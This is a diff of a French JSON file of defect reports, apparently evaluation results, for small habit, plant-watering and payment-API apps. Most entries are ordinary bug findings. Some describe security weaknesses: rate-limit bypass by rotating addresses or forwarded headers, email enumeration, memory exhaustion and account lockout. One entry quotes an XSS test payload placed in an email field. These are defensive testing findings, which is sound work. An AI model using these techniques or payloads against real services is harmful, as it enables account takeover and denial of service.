+      "preuve": "curl --path-as-is http://127.0.0.1:3111// renvoie 500 « Erreur interne » et le journal montre TypeError: Invalid URL."
+     },
+     {
+      "titre": "Les boutons « Supprimer » et les jours ne disent pas à quelle habitude ils appartiennent",
+      "gravite": "mineur",
+      "preuve": "Dans le DOM, les boutons d'une carte ont pour seuls libellés « Supprimer », « sam. 26 », « dim. 27 »… sans aria-label ni groupe nommé : hors contexte visuel (liste des boutons d'un lecteur d'écran), ils sont identiques d'une habitude à l'autre."
      }
     ]
    },
@@ -862,54 +135,985 @@
     "mineur": 7,
     "defauts": [
      {
-      "titre": "Après un chargement raté, un ajout réussi affiche une liste réduite à la nouvelle tâche : les anciennes semblent perdues",
+      "titre": "Un clic par erreur sur « Arrosée » est irréversible",
       "gravite": "moyen",
-      "preuve": "Chrome, 3 tâches en base, GET /api/taches bloqué au chargement (panne simulée) puis rétabli. Ajout de « Nouvelle » : la page affiche seulement « Nouvelle » et « 1 à faire sur 1 », sans erreur. Les filtres ne rechargent pas la liste. Les 3 anciennes sont toujours en base et reviennent au rechargement. Cause : static/app.js, l'ajout complète un tableau jamais chargé."
+      "preuve": "Le clic remplace last_watered par aujourd'hui, sans confirmation, et repousse l'échéance (dans Chrome : « À arroser » devient « Prochain arrosage : 08/01/2027 »). Ni la page ni l'API ne permettent d'annuler ou de corriger la date : la plante risque de ne pas être arrosée à temps."
      },
      {
-      "titre": "La page ne permet pas de modifier le titre d'une tâche, alors que l'API le permet",
+      "titre": "Impossible de modifier une plante (nom ou fréquence)",
       "gravite": "moyen",
-      "preuve": "static/app.js, element() : chaque ligne n'a qu'une case à cocher et « Supprimer ». Le seul PATCH envoyé par la page porte sur « faite ». Pour corriger une faute de frappe, il faut supprimer la tâche puis la ressaisir."
+      "preuve": "PUT et PATCH /api/plants/1 répondent 501 et la page n'a aucun bouton de modification. Pour corriger une faute ou changer la fréquence, il faut supprimer puis recréer la plante, ce qui perd la date du dernier arrosage."
      },
      {
-      "titre": "Une tâche supprimée ailleurs reste affichée après l'erreur « Cette tâche n'existe plus. »",
+      "titre": "La liste n'affiche ni la fréquence, ni le dernier arrosage, ni le retard",
       "gravite": "moyen",
-      "preuve": "Page ouverte, tâche supprimée par l'API (comme depuis un second onglet), puis case cochée : le message apparaît, mais la tâche reste dans la liste et le compteur indique « 4 à faire sur 4 » avec 3 tâches en base. Chaque nouveau clic redonne l'erreur jusqu'au rechargement de la page."
+      "preuve": "Texte rendu dans Chrome : « Basilic / À arroser » seulement. La fréquence saisie ne peut pas être vérifiée dans la page, et rien ne distingue une plante à arroser du jour d'une plante en retard."
      },
      {
-      "titre": "Un texte collé trop long est coupé sans avertissement",
+      "titre": "Suppression ailleurs : l'erreur s'affiche mais la liste reste périmée",
       "gravite": "mineur",
-      "preuve": "Chrome : insertion de 260 « x » dans le champ, 200 conservés et enregistrés sans message. Avec 150 émojis, il n'en reste que 100, car maxlength compte des unités UTF-16 alors que le serveur et le README annoncent 200 caractères."
+      "preuve": "Plantes supprimées par un autre client (équivalent d'un second onglet), puis clic sur « Arrosée » : message « plante introuvable » et les plantes disparues restent affichées, car run() ne rafraîchit pas après une erreur."
      },
      {
-      "titre": "Des titres invisibles ou à sens d'écriture inversé sont acceptés",
+      "titre": "Un nom long sans espace déborde de la carte et élargit la page sur mobile",
       "gravite": "mineur",
-      "preuve": "POST {\"titre\":\"\\u200b\"} : 201, et la page montre une ligne vide avec case et « Supprimer » (vérifié sur capture d'écran). POST {\"titre\":\"\\u202eabc\"} : 201. verifier_titre ne filtre que les catégories Cc et Cs."
+      "preuve": "Nom de 78 caractères, écran émulé de 390 px : la largeur de page passe à 730 px et le nom sort de son cadre (capture d'écran)."
      },
      {
-      "titre": "Coller un texte contenant une tabulation (copie depuis un tableur) est refusé avec un message qui ne dit pas quoi corriger",
+      "titre": "Serveur arrêté : message technique en anglais",
       "gravite": "mineur",
-      "preuve": "Chrome : « Lait<TAB>oeufs » saisi puis « Ajouter » : « Le titre contient un caractère interdit. ». La tâche n'est pas créée et le caractère en cause ne se distingue pas d'une espace."
+      "preuve": "Serveur coupé puis clic sur « Ajouter » : la page en français affiche « Failed to fetch », sans expliquer que l'application n'est plus lancée."
      },
      {
-      "titre": "Cocher une tâche dans le filtre « À faire » (ou la supprimer) renvoie le focus dans le champ de saisie",
+      "titre": "Un nom contenant un surrogate Unicode isolé fait planter la requête",
       "gravite": "mineur",
-      "preuve": "Chrome : filtre « À faire », focus sur la première case, clic : document.activeElement devient #titre. La case disparaît du filtre et agir() se rabat sur le champ. Au clavier, il faut retraverser la page à chaque tâche cochée ; sur téléphone, le clavier virtuel risque de s'ouvrir (non testé)."
+      "preuve": "POST /api/plants avec {\"name\":\"\\ud800\",\"every_days\":3} : curl « (52) Empty reply from server » au lieu d'un 400 ; trace UnicodeEncodeError dans le journal. Le serveur continue de tourner."
      },
      {
-      "titre": "Le texte tapé pendant l'envoi d'une tâche est effacé",
+      "titre": "Un nom invisible est accepté",
       "gravite": "mineur",
-      "preuve": "Chrome avec latence simulée de 1,5 s : « Premiere » envoyée, puis saisie de « Deuxieme en cours de frappe » avant la réponse. À la réponse, le champ est vidé et la seconde saisie est perdue (champ.value = \"\" après l'attente). Peu probable sur un serveur local rapide."
+      "preuve": "POST avec name = \"\\u200b\" (espace de largeur nulle) : 201. La plante créée n'a aucun nom visible."
      },
      {
-      "titre": "Au démarrage, une erreur sur l'emplacement de la base est présentée comme un problème de port",
+      "titre": "Méthodes non prévues : page HTML 501 en anglais au lieu d'une erreur JSON 405",
       "gravite": "mineur",
-      "preuve": "TACHES_DB=/proc/nope/t.db python3 app.py --port 0 : « Impossible d’ouvrir le port 0 (No such file or directory). Essayez : python3 app.py --port 0 ». Le conseil reprend la commande qui vient d'échouer. main() traite tout OSError de creer_serveur comme une erreur de port."
+      "preuve": "PUT, PATCH et OPTIONS sur /api/plants/1 renvoient 501 avec « <!DOCTYPE HTML> … Error response », alors que l'API répond en JSON partout ailleurs."
      },
      {
-      "titre": "HEAD et les méthodes non prévues reçoivent une page HTML en anglais au lieu d'une erreur JSON",
+      "titre": "Corps très volumineux : connexion coupée au lieu du 413 annoncé",
       "gravite": "mineur",
-      "preuve": "curl -I / : « 501 Unsupported method ('HEAD') ». curl -X FOO /api/taches : 501 en text/html (lang=\"en\"), alors que le README décrit des erreurs en JSON et que PUT reçoit bien un 405 JSON."
+      "preuve": "POST de 5 Mo sur /api/plants : le client reçoit BrokenPipeError et aucune réponse, car le serveur répond sans lire le corps puis ferme la connexion."
+     }
+    ]
+   }
+  ],
+  "equipe": [
+   {
+    "grave": 0,
+    "moyen": 2,
+    "mineur": 6,
+    "defauts": [
+     {
+      "titre": "Impossible de renommer une plante ou de changer sa fréquence d'arrosage depuis la page",
+      "gravite": "moyen",
+      "preuve": "Dans Chrome, chaque carte n'offre que « Arrosée » (ou « Annuler l'arrosage ») et « Supprimer ». L'API a pourtant PATCH /api/plantes/{id}, que static/app.js n'appelle jamais. Pour corriger un nom ou un intervalle, il faut supprimer la plante, donc perdre son historique, puis la recréer."
+     },
+     {
+      "titre": "Page restée ouverte après minuit : états périmés, et « Annuler l'arrosage » annonce une annulation qui n'a pas eu lieu",
+      "gravite": "moyen",
+      "preuve": "Menthe (1 jour) arrosée, puis date du serveur et de la page avancées d'un jour sans masquer l'onglet : la page affiche toujours « À arroser dans 1 jour » et « Annuler l'arrosage ». Un clic annonce « Arrosage annulé : Menthe », alors que le serveur ne supprime que l'arrosage du nouveau jour (il n'y en a pas) : celui de la veille reste enregistré. La liste ne se relit qu'au retour sur l'onglet ou après une action."
+     },
+     {
+      "titre": "Arroser une plante pendant qu'elle est supprimée donne une erreur 500",
+      "gravite": "mineur",
+      "preuve": "300 essais avec POST /api/plantes/{id}/arrosages et DELETE /api/plantes/{id} lancés en même temps : 31 réponses 500 au lieu de 404, avec « IntegrityError('FOREIGN KEY constraint failed') » dans le terminal. Cela suppose deux clients ou onglets agissant au même instant."
+     },
+     {
+      "titre": "Avec --port 80, toute l'application répond « Adresse non autorisée »",
+      "gravite": "mineur",
+      "preuve": "Serveur créé sur le port 80, GET / avec l'en-tête « Host: 127.0.0.1 » (forme qu'envoie un navigateur pour le port par défaut) : 403 hote_refuse. verifier_hote() exige « 127.0.0.1:80 ». Le README invite à choisir « un autre port libre »."
+     },
+     {
+      "titre": "Un nom composé de caractères invisibles est accepté : plante sans nom à l'écran",
+      "gravite": "mineur",
+      "preuve": "POST /api/plantes avec le nom U+200B (espace sans chasse) ou U+3164 : 201. U+202E (inversion du sens d'écriture) est aussi accepté. Seules les catégories Cc et Cs sont refusées."
+     },
+     {
+      "titre": "Les noms accentués sont mal classés à urgence égale",
+      "gravite": "mineur",
+      "preuve": "Trois plantes jamais arrosées : l'API les renvoie dans l'ordre « aloès », « Zamioculcas », « Éléphante ». Éléphante devrait précéder Zamioculcas ; le tri utilise casefold() sans règle française."
+     },
+     {
+      "titre": "Texte fautif « Tous les 1 jour »",
+      "gravite": "mineur",
+      "preuve": "Plante ajoutée dans Chrome avec l'intervalle 1 : la carte affiche « Tous les 1 jour » au lieu de « Tous les jours »."
+     },
+     {
+      "titre": "Certaines erreurs de l'API sortent en HTML anglais, hors du contrat documenté",
+      "gravite": "mineur",
+      "preuve": "Une ligne de requête « garbage » reçoit 400, et une adresse de 70 000 caractères reçoit 414, toutes deux en « text/html » avec <html lang=\"en\">. API.md annonce des erreurs JSON et ne mentionne pas le statut 414."
+     }
+    ]
+   },
+   {
+    "grave": 0,
+    "moyen": 2,
+    "mineur": 7,
+    "defauts": [
+     {
+      "titre": "Onglet resté ouvert après minuit : la nouvelle plante est datée de la veille",
+      "gravite": "moyen",
+      "preuve": "Chrome avec horloge simulée : page ouverte le 31/12 à 23 h 50, horloge passée au 01/01 à 8 h, événement visibilitychange. Le champ « Dernier arrosage » et son max restent à 2026-12-31. Ajouter « Lendemain » sans toucher à la date enregistre dernierArrosage=2026-12-31 et joursRestants=6 au lieu de 7. viderFormulaire() (public/app.js) n'est pas rappelé au changement de jour ; le max interdit aussi de choisir le jour même."
+     },
+     {
+      "titre": "Noms ordinaires refusés : espace insécable et émojis composés, avec un message trompeur",
+      "gravite": "moyen",
+      "preuve": "POST /api/plantes avec « Ficus\\u00a0: salon », « Aloe\\u202f! » ou « 👩‍🌾 Tomates » : 422 « Le nom doit faire de 1 à 60 caractères, sur une ligne. », alors que le nom est court et sur une seule ligne. Cause : valeur.isprintable() dans plantes.py, qui sert aussi au champ Pièce."
+     },
+     {
+      "titre": "Vider la date en modification affiche « modification enregistrée » sans rien changer",
+      "gravite": "mineur",
+      "preuve": "Dans Chrome : Modifier « Ficus » (dernier arrosage 2026-12-25), effacer la date, Enregistrer. Message « Ficus : modification enregistrée. », date toujours 2026-12-25. app.js retire le champ vide de la requête sans le dire."
+     },
+     {
+      "titre": "Plante supprimée depuis un autre onglet : le formulaire reste bloqué sur elle et la carte reste affichée",
+      "gravite": "mineur",
+      "preuve": "Plante « Fantome » affichée, supprimée par DELETE à côté, puis Modifier et Enregistrer : erreur « Cette plante n'existe pas ou a été supprimée », la carte reste, le titre reste « Modifier la plante ». Les saisies suivantes (Zamia, Éléphant, Aloe) sont parties en modification de la plante disparue et n'ont pas été ajoutées."
+     },
+     {
+      "titre": "« Annuler » écrase une date modifiée entre-temps",
+      "gravite": "mineur",
+      "preuve": "Dans Chrome : « Arrosée » sur Ficus (date précédente 2026-12-25), puis PATCH externe dernierArrosage=2026-12-31, puis clic sur « Annuler » resté affiché : la date revient à 2026-12-25 avec « arrosage annulé ». La correction faite à côté est perdue."
+     },
+     {
+      "titre": "Tri alphabétique faux pour les noms accentués",
+      "gravite": "mineur",
+      "preuve": "Trois plantes à la même échéance, Zamia, Éléphant et Aloe : la liste affiche Aloe, Zamia, Éléphant. La clé de tri nom.casefold() place les lettres accentuées après z."
+     },
+     {
+      "titre": "Nom avec émojis tronqué sans avertissement dans le formulaire, bien avant 60 caractères",
+      "gravite": "mineur",
+      "preuve": "Saisie de 40 « 🌵 » dans le champ Nom sous Chrome : la plante est enregistrée avec 30 seulement. maxlength=\"60\" compte des unités UTF-16, alors que l'API accepte 60 caractères."
+     },
+     {
+      "titre": "Texte « tous les 1 j » pour un arrosage quotidien",
+      "gravite": "mineur",
+      "preuve": "Ajout d'une plante avec un intervalle de 1 : la carte affiche « Demain » puis « tous les 1 j » au lieu de « tous les jours »."
+     },
+     {
+      "titre": "Corps très volumineux : connexion coupée au lieu de la réponse 413 annoncée",
+      "gravite": "mineur",
+      "preuve": "POST /api/plantes avec 5 000 000 d'octets (http.client) : BrokenPipeError, aucune réponse lue. Avec 20 000 octets, on reçoit bien 413. Le serveur répond sans lire le corps puis ferme la connexion."
+     }
+    ]
+   }
+  ]
+ },
+ "api-ouverture": {
+  "rapide": [
+   {
+    "grave": 1,
+    "moyen": 4,
+    "mineur": 5,
+    "defauts": [
+     {
+      "titre": "Un paiement confirmé (201) est perdu après un échec d'écriture du journal",
+      "gravite": "grave",
+      "preuve": "Disque plein simulé sur une copie (ulimit -f 1) : 10 paiements en 201, le 11e en 500 laisse une ligne tronquée sans saut de ligne. Limite levée (prlimit), le paiement suivant répond 201 mais est collé à ce fragment : `...\"date\":\"2027-01-01T06{\"id\":88688370898515,...,\"montant\":5000,...}`. La ligne n'est plus du JSON lisible (serveur.js:126)."
+     },
+     {
+      "titre": "La limite d'essais de mot de passe ne protège pas un compte contre plusieurs adresses",
+      "gravite": "moyen",
+      "preuve": "Avec PROXY=1, 50 mauvais mots de passe sur a@ex.test depuis 5 adresses (10 chacune) : 50 réponses 401, aucun 429. Le README annonce « 429 après 10 échecs en 15 minutes sur un compte » ; le compteur est en réalité par couple adresse + compte (serveur.js:68). En changeant d'adresse (IPv6, botnet), on continue à essayer."
+     },
+     {
+      "titre": "La mémoire grossit sans limite, même pour une adresse déjà bloquée",
+      "gravite": "moyen",
+      "preuve": "Après blocage de l'adresse (429), 200 000 connexions avec des emails différents font passer la mémoire du processus de 223 à 559 Mo ; avec le même email : de 202 à 212 Mo. Un compteur est créé pour chaque nouvel email avant le test de blocage et gardé au moins 15 minutes (serveur.js:67-68). Sans authentification, cela permet d'épuiser la mémoire de l'unique processus."
+     },
+     {
+      "titre": "PUT /moi accepte des téléphones sans aucun chiffre",
+      "gravite": "moyen",
+      "preuve": "PUT /moi {\"telephone\":\"      \"} répond 200 et remplace le numéro par six espaces ; \"(((...)))\" est accepté aussi. Le numéro du client est perdu (serveur.js:104)."
+     },
+     {
+      "titre": "PUT /moi accepte des emails invalides, avec caractères de contrôle ou balises HTML",
+      "gravite": "moyen",
+      "preuve": "Réponses 200 et valeur enregistrée pour \"x\\u0000\\u0007@b.c\", \"<img/src=x/onerror=alert(1)>@b.co\" et \"a@b..c\" (serveur.js:101). L'email sert d'identifiant de connexion ; les balises seraient exécutées par une interface qui l'afficherait sans l'échapper (aucune n'est livrée ici)."
+     },
+     {
+      "titre": "L'outil accepte un mot de passe de plus de 200 caractères avec lequel on ne peut jamais se connecter",
+      "gravite": "mineur",
+      "preuve": "hacher-mot-de-passe.js avec 201 caractères : code 0 et empreinte produite. Avec cette empreinte dans le fichier, POST /connexion avec ce même mot de passe répond 401 « identifiants incorrects » (serveur.js:64)."
+     },
+     {
+      "titre": "Des connexions simultanées avec le bon mot de passe sont refusées en 429",
+      "gravite": "mineur",
+      "preuve": "20 connexions simultanées et justes sur un même compte, sans aucun échec préalable : 10 réponses 200 et 10 réponses 429. Les essais sont comptés comme des échecs tant que la vérification n'est pas finie (serveur.js:74)."
+     },
+     {
+      "titre": "Le démarrage réussit alors que le journal des paiements ne peut pas être écrit",
+      "gravite": "mineur",
+      "preuve": "JOURNAL dans un dossier inexistant : le serveur affiche « API prête » et GET /sante répond {ok:true}, mais tout POST /paiements répond 500 (cas 500 joué par l'essai livré). Une erreur de réglage n'apparaît qu'au premier encaissement."
+     },
+     {
+      "titre": "Un site web autorisé ne peut pas lire le délai Retry-After",
+      "gravite": "mineur",
+      "preuve": "Avec CORS_ORIGINES, la réponse 429 porte retry-after: 900 mais aucun Access-Control-Expose-Headers : le navigateur masque cet en-tête au code du site, alors que le README dit d'y lire le délai (serveur.js:45). Constaté sur les en-têtes, non joué dans un navigateur."
+     },
+     {
+      "titre": "Un compte sans formule est accepté au démarrage et la réponse ne respecte pas le format annoncé",
+      "gravite": "mineur",
+      "preuve": "Fichier de comptes sans le champ formule : le serveur démarre, GET /abonnements/1 répond {\"id\":1,\"email\":\"a@ex.test\",\"montant\":2990}, sans la formule promise par le README (serveur.js:18-19)."
+     }
+    ]
+   },
+   {
+    "grave": 1,
+    "moyen": 3,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "Après une écriture partielle du journal, le paiement suivant reçoit 201 mais devient illisible",
+      "gravite": "grave",
+      "preuve": "Disque plein simulé (ulimit -f 1, journal prérempli à 991 octets) : le paiement de 111 répond 500 et laisse un début de ligne sans saut de ligne dans le journal. Après redémarrage sans la limite, le paiement de 222 répond 201, mais il est collé à ce fragment : {\"id\":…,\"abonnement\"{\"id\":…,\"abonnement\":2,\"montant\":222,…}. La ligne n'est plus du JSON valide, le paiement confirmé est perdu pour qui relit le journal. Cause : serveur.js:108 ajoute la ligne sans vérifier que la précédente est terminée ni annuler une écriture partielle."
+     },
+     {
+      "titre": "Une rafale de connexions avec des e-mails différents fait chuter le débit du serveur, sans authentification",
+      "gravite": "moyen",
+      "preuve": "Depuis une seule adresse, POST /connexion avec un e-mail aléatoire à chaque fois (50 connexions simultanées). Une fois l'adresse bloquée (429), le débit mesuré passe de 3876 req/s (10 000 requêtes) à 577 (20 000), 461 (30 000) puis 332 (40 000). Cause : serveur.js:56-57 crée une entrée par e-mail même pour une requête refusée, et serveur.js:43 reparcourt toute la table à chaque appel au-delà de 10 000 entrées, sans rien supprimer avant 15 minutes. La poursuite de la dégradation au-delà de 40 000 requêtes n'a pas été mesurée."
+     },
+     {
+      "titre": "compte.js crée un abonnement payant à 0 centime si le montant est oublié",
+      "gravite": "moyen",
+      "preuve": "`node compte.js c.json pas-un-email abonne abc mensuelle` (sans montant) affiche « compte 3 créé » et enregistre formule mensuelle, montant 0. GET /abonnements/:id rendra ce montant. Cause : compte.js:53, montant = '0' par défaut, quelle que soit la formule."
+     },
+     {
+      "titre": "Un paiement est accepté sur le compte d'un gérant, qui n'a pas d'abonnement",
+      "gravite": "moyen",
+      "preuve": "POST /paiements {\"abonnement\":1,\"montant\":2990}, où 1 est un gérant (formule null), répond 201 {id}. Le README dit que abonnement est le numéro de l'abonné : une erreur de numéro est enregistrée au lieu d'être refusée (serveur.js:104)."
+     },
+     {
+      "titre": "PUT /moi répond 200 sans rien changer quand le corps n'est pas annoncé en JSON",
+      "gravite": "mineur",
+      "preuve": "PUT /moi avec le corps email=neuf@x.test en application/x-www-form-urlencoded répond 200, avec l'e-mail inchangé (a@x.test). Le client croit la modification faite. Le README demande du JSON, mais la requête non conforme n'est pas refusée."
+     },
+     {
+      "titre": "Un téléphone sans aucun chiffre est accepté",
+      "gravite": "mineur",
+      "preuve": "PUT /moi {\"telephone\":\"((((((\"} répond 200 et enregistre cette valeur à la place du numéro, alors que le README annonce 400 si invalide (serveur.js:91)."
+     },
+     {
+      "titre": "compte.js accepte un e-mail et un téléphone invalides",
+      "gravite": "mineur",
+      "preuve": "`node compte.js c.json pas-un-email abonne abc mensuelle` crée le compte avec email \"pas-un-email\" et telephone \"abc\", deux valeurs que PUT /moi refuserait (compte.js:23-26 et 59)."
+     },
+     {
+      "titre": "La mise en service échoue si le dossier des comptes n'existe pas, et le README ne dit pas de le créer",
+      "gravite": "mineur",
+      "preuve": "`node compte.js <dossier absent>/comptes.json z@x.test gerant 0100000000` demande le mot de passe puis échoue : « ENOENT: no such file or directory, open '…/comptes.json.tmp' ». L'étape 2 du README utilise /var/club sans étape de création."
+     }
+    ]
+   }
+  ],
+  "equipe": [
+   {
+    "grave": 2,
+    "moyen": 4,
+    "mineur": 8,
+    "defauts": [
+     {
+      "titre": "Les changements faits par PUT /moi sont perdus au redémarrage",
+      "gravite": "grave",
+      "preuve": "PUT /moi {email:'neuve@exemple.test', telephone:'06 11 22 33 44'} répond 200. Après arrêt et relance : connexion avec le nouvel email 401, avec l'ancien 200, téléphone revenu à '01 99 00 00 01'. Les fiches ne sont qu'en mémoire (serveur.js, tableau abonnes) et le README ne le dit pas."
+     },
+     {
+      "titre": "Après une écriture interrompue, le paiement suivant répond 201 mais son enregistrement est illisible",
+      "gravite": "grave",
+      "preuve": "Journal limité à 1 ko (ulimit -f 1, simule un disque plein) : un premier POST /paiements répond 500 et laisse une ligne tronquée. Limite levée et serveur relancé, le paiement suivant (29900) répond 201, mais il est collé au fragment sur la même ligne : JSON.parse échoue."
+     },
+     {
+      "titre": "Avec un simple jeton, on change l'email de connexion sans mot de passe et le titulaire ne peut plus se connecter",
+      "gravite": "moyen",
+      "preuve": "Avec le jeton du gérant : PUT /moi {email:'intrus@exemple.test'} répond 200 sans confirmation. La connexion avec gerance@exemple.test donne alors 401 et l'ancien jeton reste valable (200). Suppose un jeton volé ou un téléphone laissé ouvert."
+     },
+     {
+      "titre": "La limite des essais de connexion se contourne en changeant d'adresse IPv6 dans un même /64",
+      "gravite": "moyen",
+      "preuve": "TRUST_PROXY=1 : 100 mots de passe faux sur le compte gérant, chacun depuis une adresse différente de 2001:db8:1:1::/64 (X-Forwarded-For simulant le proxy) : 100 réponses 401, aucun 429. Aucun plafond par compte."
+     },
+     {
+      "titre": "Tout abonné peut tester sans limite quels emails ont un compte",
+      "gravite": "moyen",
+      "preuve": "Avec le jeton de lina, 500 PUT /moi {email:'marc@exemple.test'} à la suite : 500 réponses 409, aucune 429. Le 409 est documenté, mais son usage répété n'est pas freiné."
+     },
+     {
+      "titre": "L'application mobile n'a aucun moyen documenté de connaître le numéro d'abonné après connexion",
+      "gravite": "moyen",
+      "preuve": "POST /connexion ne rend que {jeton}, et GET /abonnements/:id exige le numéro. Il faut décoder le jeton, ce que le README ne dit pas, ou envoyer un PUT /moi vide ({}), qui rend la fiche."
+     },
+     {
+      "titre": "Le serveur démarre et se dit en bonne santé alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "mineur",
+      "preuve": "JOURNAL dans un dossier inexistant (cas du défaut /var/club/, absent ici) : 'API prête', puis POST /paiements répond 500. Le README exige le dossier, mais sa mise en route ne dit pas de le créer et rien n'est vérifié au démarrage."
+     },
+     {
+      "titre": "La commande « npm start » annoncée ignore le fichier .env",
+      "gravite": "mineur",
+      "preuve": "Avec un .env contenant JWT_SECRET, « npm start » s'arrête : 'la variable JWT_SECRET est obligatoire'. Le haut du README annonce 'npm install && npm start' ; seule l'étape 3 donne 'node --env-file=.env serveur.js'."
+     },
+     {
+      "titre": "Des connexions simultanées avec le bon mot de passe reçoivent 429",
+      "gravite": "mineur",
+      "preuve": "8 POST /connexion corrects en parallèle sur le même compte : 5 réponses 200, puis 3 réponses 429. Les essais sont comptés avant la vérification du mot de passe."
+     },
+     {
+      "titre": "Un format non pris en charge donne 422 au lieu du 415 documenté",
+      "gravite": "mineur",
+      "preuve": "POST /connexion en application/x-www-form-urlencoded, text/plain ou sans Content-Type : 422 'email et motdepasse sont attendus'."
+     },
+     {
+      "titre": "Certaines erreurs n'ont pas le corps JSON {erreur} promis",
+      "gravite": "mineur",
+      "preuve": "Requête HTTP/1.1 sans en-tête Host : 400 au corps vide. Requête avec 'Expect: abc' : 417 au corps vide, statut non documenté."
+     },
+     {
+      "titre": "PUT /moi accepte des emails mal formés, qui deviennent l'identifiant de connexion",
+      "gravite": "mineur",
+      "preuve": "'.a..b.@exemple.test', 'a@-x-.test' et 'a@x.1' sont acceptés avec 200."
+     },
+     {
+      "titre": "Un téléphone conforme à la règle documentée peut être refusé",
+      "gravite": "mineur",
+      "preuve": "PUT /moi {telephone:'(12) 345'} (8 caractères, tous autorisés) : 422. Le code exige en plus 6 chiffres, ce que le README ne dit pas."
+     },
+     {
+      "titre": "Un site web autorisé ne peut pas lire l'en-tête Retry-After",
+      "gravite": "mineur",
+      "preuve": "Avec ORIGINES réglé, la réponse 429 à cette origine porte Retry-After: 900 mais pas d'Access-Control-Expose-Headers : un navigateur le masque au script. Sans effet sur une application mobile native."
+     }
+    ]
+   },
+   {
+    "grave": 1,
+    "moyen": 3,
+    "mineur": 6,
+    "defauts": [
+     {
+      "titre": "Un changement d'email ou de téléphone répond 200 puis est perdu au redémarrage (limite écrite dans le README)",
+      "gravite": "grave",
+      "preuve": "DEMO : lina fait PUT /moi {email:'neuve@exemple.test'} → 200. Serveur redémarré : connexion avec neuve@ → 401, avec l'ancien lina@ → 200. Le client croit son changement enregistré et ne peut plus se connecter avec sa nouvelle adresse."
+     },
+     {
+      "titre": "L'email, qui sert d'identifiant, se change sans redemander le mot de passe",
+      "gravite": "moyen",
+      "preuve": "Avec le seul jeton de lina : PUT /moi {email:'voleur@exemple.test'} → 200 ; ensuite POST /connexion avec lina@exemple.test et son bon mot de passe → 401. Un jeton volé (valable 12 h, non révocable) permet de verrouiller le compte, jusqu'au redémarrage."
+     },
+     {
+      "titre": "PUT /moi permet à un abonné de découvrir sans limite les emails des autres comptes, gérant compris",
+      "gravite": "moyen",
+      "preuve": "2000 PUT /moi en environ 2 s avec {email:candidat, telephone:'!'} : 409 exactement pour gerance@exemple.test et marc@exemple.test, 400 pour les autres, aucun 429. Le téléphone invalide évite toute modification du compte de l'attaquant. Les emails trouvés peuvent ensuite être visés sur /connexion."
+     },
+     {
+      "titre": "Le serveur démarre et /sante répond ok alors qu'aucun paiement ne peut être enregistré",
+      "gravite": "moyen",
+      "preuve": "JOURNAL=/tmp/sondes/nexiste/p.jsonl (dossier absent) : 'API prête', GET /sante → 200 {ok:true}, POST /paiements → 500 'paiement non enregistré'. Le défaut /var/club/ est concerné si le dossier n'est pas créé : la panne n'apparaît qu'au premier encaissement."
+     },
+     {
+      "titre": "PUT /moi accepte des caractères invisibles ou de contrôle dans l'email : deux comptes peuvent afficher la même adresse",
+      "gravite": "mineur",
+      "preuve": "lina envoie email='marc@exemple.test\\u200b' → 200 (pas de 409) ; le gérant lit sur l'abonnement 1 une adresse visuellement identique à celle de marc. 'a\\u0000\\u202e@b.c' est aussi accepté (200)."
+     },
+     {
+      "titre": "Site web (CORS_ORIGINES) : l'en-tête Retry-After, que le README demande de respecter, est illisible par le navigateur",
+      "gravite": "mineur",
+      "preuve": "CORS_ORIGINES=https://site.test, 6e essai faux avec Origin → 429 avec retry-after: 900 et access-control-allow-origin, mais sans access-control-expose-headers. Constaté sur les en-têtes (pas dans un navigateur) ; selon la règle CORS, le script de la page ne peut pas lire Retry-After."
+     },
+     {
+      "titre": "TRUST_PROXY : si le relais écrit 'IP:port' dans X-Forwarded-For, la limite d'essais ne bloque plus",
+      "gravite": "mineur",
+      "preuve": "TRUST_PROXY=1, 12 mots de passe faux sur lina avec X-Forwarded-For 203.0.113.7:5000 à :5011 → douze 401, aucun 429. Ne touche que les relais qui ajoutent le port ; celui de l'hébergeur reste à vérifier."
+     },
+     {
+      "titre": "hacher.js accepte un mot de passe de plus de 200 caractères, que la connexion refuse toujours",
+      "gravite": "mineur",
+      "preuve": "Mot de passe de 250 caractères haché par hacher.js, mis dans COMPTES, puis POST /connexion avec ce même mot de passe → 401."
+     },
+     {
+      "titre": "hacher.js sans retour à la ligne final : code 0, aucune sortie, aucun message",
+      "gravite": "mineur",
+      "preuve": "Entrée 'phrase-longue-d-essai' envoyée sans saut de ligne (cas d'un script) → status 0, stdout vide, stderr vide."
+     },
+     {
+      "titre": "Un mot de passe accentué saisi en forme Unicode décomposée est refusé",
+      "gravite": "mineur",
+      "preuve": "verifier('été-à-la-plage' en NFD, hacher(même texte en NFC)) → false : aucune normalisation. Essayé sur les fonctions de comptes.js, pas depuis un appareil réel."
+     }
+    ]
+   }
+  ],
+  "seul": [
+   {
+    "grave": 3,
+    "moyen": 6,
+    "mineur": 4,
+    "defauts": [
+     {
+      "titre": "Les changements d'email et de téléphone sont perdus au redémarrage",
+      "gravite": "grave",
+      "preuve": "PUT /moi (email nouvelle@exemple.test) répond 200. Après redémarrage : connexion avec la nouvelle adresse = 401, avec l'ancienne = 200, et GET /abonnements/1 rend lina@exemple.test. Les fiches n'existent qu'en mémoire (tableau `abonnes` de serveur.js)."
+     },
+     {
+      "titre": "Comptes de démonstration actifs, avec un mot de passe publié dans les tests",
+      "gravite": "grave",
+      "preuve": "POST /connexion {lina@exemple.test, velo-2026} répond 200 sur le serveur tel que livré ; ce mot de passe est écrit en clair dans test/api.test.js, et les empreintes de lina et marc sont en dur dans serveur.js. Quiconque a lu le code peut lire et modifier la fiche de lina."
+     },
+     {
+      "titre": "Après une écriture partielle du journal, le paiement suivant est confirmé mais illisible",
+      "gravite": "grave",
+      "preuve": "Journal limité en taille (ulimit -f, pour simuler un disque plein) : le 1er POST /paiements répond 500 mais laisse un fragment sans fin de ligne. Limite levée, le 2e répond 201 et sa ligne est collée au fragment : `{\"id\":…,\"abonnement\":1,{\"id\":…,\"abonnement\":2,\"montant\":29900,…}`, qui n'est pas du JSON valide."
+     },
+     {
+      "titre": "Un paiement renvoyé est enregistré deux fois",
+      "gravite": "moyen",
+      "preuve": "Deux POST /paiements identiques {abonnement:1, montant:2990}, avec le même en-tête Idempotency-Key, répondent 201 avec deux id différents et écrivent deux lignes. Un réessai après coupure réseau ou un double clic compte donc double. Le README ne promet pas de dédoublonnage."
+     },
+     {
+      "titre": "Aucune borne ni cohérence sur le montant d'un paiement",
+      "gravite": "moyen",
